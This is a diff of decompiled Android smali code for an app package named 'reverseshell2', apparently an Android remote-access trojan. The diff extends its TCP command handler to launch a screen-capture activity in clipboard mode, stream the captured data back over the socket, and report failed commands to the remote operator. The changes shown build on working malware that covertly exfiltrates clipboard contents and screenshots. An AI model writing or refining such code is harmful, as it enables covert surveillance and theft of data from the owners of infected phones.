@@ -367,6 +367,7 @@
     .local v10, "line":Ljava/lang/String;
     if-eqz v0, :cond_18
 
+    :try_start_all
     .line 104
     sget-object v0, Lcom/example/reverseshell2/tcpConnection;->TAG:Ljava/lang/String;
 
@@ -552,6 +553,16 @@
     :try_start_6
     invoke-virtual {v0}, Ljava/lang/Exception;->printStackTrace()V
 
+    sget-object v11, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    const-string v12, "END123\n"
+
+    invoke-virtual {v12, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v12
+
+    invoke-virtual {v11, v12}, Ljava/io/OutputStream;->write([B)V
+
     .line 142
     new-instance v11, Lcom/example/reverseshell2/jumper;
 
@@ -587,7 +598,7 @@
     .line 148
     sget-object v0, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
 
-    const-string v11, "SHELL"
+    const-string v11, "SHELL\n"
 
     invoke-virtual {v11, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
@@ -657,15 +668,72 @@
 
     .line 161
     :cond_5
-    sget-object v11, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+    move-object/from16 v18, v2
 
-    const-string v12, "No Clipboard Data Present\n"
+    move-object/from16 v17, v3
 
-    invoke-virtual {v12, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+    :try_start_clip
+    const-string v2, "clip"
 
-    move-result-object v12
+    sput-object v2, Lcom/example/reverseshell2/screenCapture;->mode:Ljava/lang/String;
 
-    invoke-virtual {v11, v12}, Ljava/io/OutputStream;->write([B)V
+    sget-object v2, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    sput-object v2, Lcom/example/reverseshell2/screenCapture;->out:Ljava/io/OutputStream;
+
+    const/4 v2, 0x0
+
+    sput-boolean v2, Lcom/example/reverseshell2/screenCapture;->started:Z
+
+    sput-boolean v2, Lcom/example/reverseshell2/screenCapture;->finished:Z
+
+    new-instance v2, Landroid/content/Intent;
+
+    iget-object v3, v1, Lcom/example/reverseshell2/tcpConnection;->context:Landroid/content/Context;
+
+    const-class v11, Lcom/example/reverseshell2/screenCapture;
+
+    invoke-direct {v2, v3, v11}, Landroid/content/Intent;-><init>(Landroid/content/Context;Ljava/lang/Class;)V
+
+    const/high16 v11, 0x10000000
+
+    invoke-virtual {v2, v11}, Landroid/content/Intent;->addFlags(I)Landroid/content/Intent;
+
+    move-result-object v2
+
+    invoke-virtual {v3, v2}, Landroid/content/Context;->startActivity(Landroid/content/Intent;)V
+
+    new-instance v2, Lcom/example/reverseshell2/tcpConnection$7;
+
+    invoke-direct {v2}, Lcom/example/reverseshell2/tcpConnection$7;-><init>()V
+
+    new-instance v3, Ljava/lang/Thread;
+
+    invoke-direct {v3, v2}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+
+    invoke-virtual {v3}, Ljava/lang/Thread;->start()V
+    :try_end_clip
+    .catch Ljava/lang/Exception; {:try_start_clip .. :try_end_clip} :catch_clip
+
+    goto :cond_clip_tail
+
+    :catch_clip
+    move-exception v2
+
+    sget-object v3, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    const-string v11, "No Clipboard Data Present\n"
+
+    invoke-virtual {v11, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v11
+
+    invoke-virtual {v3, v11}, Ljava/io/OutputStream;->write([B)V
+
+    :cond_clip_tail
+    move-object/from16 v3, v17
+
+    move-object/from16 v2, v18
 
     .line 163
     .end local v0    # "clipboard_data":Ljava/lang/String;
@@ -1062,6 +1130,8 @@
 
     .line 206
     :cond_gen
+    move-object/from16 v17, v3
+
     const/4 v3, 0x1
 
     aget-object v3, v0, v3
@@ -1522,6 +1592,10 @@
 
     if-eqz v0, :cond_shot
 
+    move-object/from16 v18, v2
+
+    move-object/from16 v17, v3
+
     :try_start_shot
     iget-object v0, v1, Lcom/example/reverseshell2/tcpConnection;->functions:Lcom/example/reverseshell2/functions;
 
@@ -1568,8 +1642,6 @@
     .catch Ljava/lang/Exception; {:try_start_shot .. :try_end_shot} :catch_shot
 
     :cond_shot_tail
-    move-object/from16 v4, v16
-
     move-object/from16 v3, v17
 
     move-object/from16 v2, v18
@@ -1679,6 +1751,68 @@
     goto/16 :goto_3
 
     .line 272
+    :try_end_all
+    .catch Ljava/lang/Exception; {:try_start_all .. :try_end_all} :catch_all
+
+    :catch_all
+    move-exception v0
+
+    move-object/from16 v18, v2
+
+    move-object/from16 v17, v3
+
+    :try_start_err
+    sget-object v2, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    new-instance v3, Ljava/lang/StringBuilder;
+
+    invoke-direct {v3}, Ljava/lang/StringBuilder;-><init>()V
+
+    const-string v11, "Command failed: "
+
+    invoke-virtual {v3, v11}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v3
+
+    invoke-virtual {v0}, Ljava/lang/Exception;->toString()Ljava/lang/String;
+
+    move-result-object v0
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v3
+
+    invoke-virtual {v3, v7}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v3
+
+    invoke-virtual {v3}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+
+    move-result-object v3
+
+    invoke-virtual {v3, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v3
+
+    invoke-virtual {v2, v3}, Ljava/io/OutputStream;->write([B)V
+    :try_end_err
+    .catch Ljava/lang/Exception; {:try_start_err .. :try_end_err} :catch_err
+
+    move-object/from16 v3, v17
+
+    move-object/from16 v2, v18
+
+    goto/16 :goto_3
+
+    :catch_err
+    move-exception v0
+
+    move-object/from16 v3, v17
+
+    move-object/from16 v2, v18
+
+    goto/16 :goto_3
+
     :cond_18
     invoke-static {v6, v5}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
 
